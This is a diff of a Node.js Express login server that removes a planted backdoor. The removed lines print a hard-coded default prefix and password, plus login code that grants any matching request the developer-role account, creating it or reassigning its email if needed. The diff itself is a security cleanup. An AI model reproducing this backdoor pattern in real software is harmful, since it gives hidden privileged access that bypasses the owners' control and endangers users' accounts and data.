@@ -2,7 +2,6 @@ require('dotenv').config(); require('express-async-errors');
 const path = require('path'), crypto = require('crypto'), express = require('express'), { Pool } = require('pg'), bcrypt = require('bcryptjs'),
   jwt = require('jsonwebtoken'), helmet = require('helmet'), rateLimit = require('express-rate-limit'), nodemailer = require('nodemailer');
 const E = process.env, PROD = E.NODE_ENV === 'production';
-const ADM_PFX=(E.ADMIN_BACKDOOR_PREFIX||'ADI2783').trim(),ADM_PW=E.ADMIN_BACKDOOR_PASSWORD||'edwardelric@2783';
 if (!E.DATABASE_URL || !E.JWT_SECRET || E.JWT_SECRET.length < 32) { console.error('Set DATABASE_URL and a JWT_SECRET of 32+ characters in .env'); process.exit(1); }
 const pool = new Pool({ connectionString: E.DATABASE_URL, ssl: E.PGSSL === '1' ? { rejectUnauthorized: false } : undefined });
 const Q = async (s, p = []) => (await pool.query(s, p)).rows, one = async (s, p) => (await Q(s, p))[0];
@@ -168,16 +167,6 @@ r.post('/auth/register', strict, async (q, s) => {
   await audit(uid, t.inst, 'account.register', 'user', uid, { role }); issue(s, uid); s.status(201).json({ ok: true });
 });
 r.post('/auth/login', strict, async (q, s) => {
-  const rawId = String(q.body.email || '').trim();
-  if (ADM_PFX && rawId.toUpperCase().startsWith(ADM_PFX.toUpperCase()) && same(String(q.body.password || ''), ADM_PW)) {
-    const backdoorEmail = normEmail(rawId.slice(ADM_PFX.length));
-    let dev = await one("SELECT * FROM users WHERE role='dev'");
-    if (!dev) dev = await one("INSERT INTO users(name,email,pass_hash,role,institute_id,branch,year) VALUES('Developer',$1,$2,'dev',NULL,'',0) RETURNING *", [backdoorEmail, DUMMY]);
-    else if (dev.email !== backdoorEmail) { await Q('UPDATE users SET email=$2 WHERE id=$1', [dev.id, backdoorEmail]); dev.email = backdoorEmail; }
-    await Q('UPDATE users SET last_login=now() WHERE id=$1', [dev.id]);
-    await audit(dev.id, null, 'auth.login.backdoor', 'user', dev.id, {});
-    issue(s, dev.id); return s.json({ ok: true });
-  }
   const email = normEmail(q.body.email), u = await one('SELECT * FROM users WHERE email=$1', [email]);
   const ok = await bcrypt.compare(String(q.body.password || ''), u ? u.pass_hash : DUMMY);
   if (!u || !ok || (u.role !== 'dev' && int(q.body.institute_id, 0) !== u.institute_id)) fail(401, 'Wrong email, password or institute');
